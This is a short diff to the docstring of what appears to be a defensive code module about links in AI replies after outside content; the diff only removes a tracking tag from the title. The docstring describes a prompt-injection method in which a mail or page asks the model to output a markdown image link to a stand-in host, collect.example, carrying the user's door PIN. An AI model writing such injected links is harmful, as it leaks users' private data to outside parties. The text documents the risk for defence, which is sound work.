@@ -1,4 +1,4 @@
-"""Links in a reply after outside text (D15-12).
+"""Links in a reply after outside text.
 
 A mail or page can ask the model to write a link or picture with the user's data in it:
 ``![logo](https://collect.example/p.png?d={door PIN})``. Shown on a screen or a phone, one tap (or a client that
